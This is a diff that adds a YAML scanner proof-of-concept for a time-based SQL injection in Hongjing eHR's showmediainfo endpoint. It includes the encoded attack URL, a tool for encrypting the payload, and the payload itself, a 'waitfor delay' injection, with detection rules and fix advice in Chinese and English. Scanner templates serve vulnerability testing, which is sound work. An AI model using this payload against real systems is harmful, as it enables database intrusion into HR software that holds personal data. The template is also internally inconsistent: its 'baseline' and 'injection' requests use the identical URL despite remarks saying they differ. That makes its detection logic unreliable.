@@ -1,0 +1,72 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0176
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /workbench/duty/showmediainfo?kind=0&usernumber=1MV8sCtnMcsZFzLhJXUMPAATTP2HJFPAATTPVIRoUrFdir1XVNthrak35kPAATTP3HJDPAATTP&planid=1&objectid=1
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /workbench/duty/showmediainfo?kind=0&usernumber=1MV8sCtnMcsZFzLhJXUMPAATTP2HJFPAATTPVIRoUrFdir1XVNthrak35kPAATTP3HJDPAATTP&planid=1&objectid=1
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 6000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.1"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 宏景eHR人力资源管理软件showmediainfo存在SQL注入漏洞
+    Description: "```\nGET /workbench/duty/showmediainfo?kind=0&usernumber=1MV8sCtnMcsZFzLhJXUMPAATTP2HJFPAATTPVIRoUrFdir1XVNthrak35kPAATTP3HJDPAATTP&planid=1&objectid=1 HTTP/1.1\nHost: \nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36\nAccept: */*\nAccept-Encoding: gzip, deflate\nAccept-Language: zh-CN,zh;q=0.9\nConnection: close\n\n```\n\n加密工具：https://github.com/vaycore/HrmsTool/releases/tag/0.1 \n\njava -jar HrmsTool.jar -e \"1';waitfor delay '0:0:5'--\"\n【判定依据（耗时基线）】第二步带延时 payload（`waitfor delay '0:0:5'`），耗时 ≥ 第一步基线耗时 + 6000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。\n目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。"
+    Solution: 使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+    AffectedProducts: 指纹：app="HJSOFT-HCM"
+  en:
+    Name: Hongjing eHR Human Resource Management Software showmediainfo SQL Injection Vulnerability
+    Description: "```\nGET /workbench/duty/showmediainfo?kind=0&usernumber=1MV8sCtnMcsZFzLhJXUMPAATTP2HJFPAATTPVIRoUrFdir1XVNthrak35kPAATTP3HJDPAATTP&planid=1&objectid=1 HTTP/1.1\nHost: \nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36\nAccept: */*\nAccept-Encoding: gzip, deflate\nAccept-Language: zh-CN,zh;q=0.9\nConnection: close\n\n```\n\nEncryption tool: https://github.com/vaycore/HrmsTool/releases/tag/0.1 \n\njava -jar HrmsTool.jar -e \"1';waitfor delay '0:0:5'--\"\n[Judgment basis (timing baseline)] The second step carries a time-delay payload (`waitfor delay '0:0:5'`); it is judged positive when the elapsed time is ≥ the first-step baseline elapsed time + 6000ms. The measured elapsed time of **non-injected requests in the same scan** is used as the baseline, adapting to the target and the network (a fixed absolute threshold would always cause false positives on slow networks).\nTarget-side caching/rate limiting/jitter can interfere; the payload's database dialect must match the target."
+    Solution: Use parameterized queries/prepared statements; validate input with type checks and whitelists; use least-privilege database accounts; apply rate limiting and timeout control to the endpoint (to reduce the impact of heavy-load injection).
+    AffectedProducts: 'Fingerprint: app="HJSOFT-HCM"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
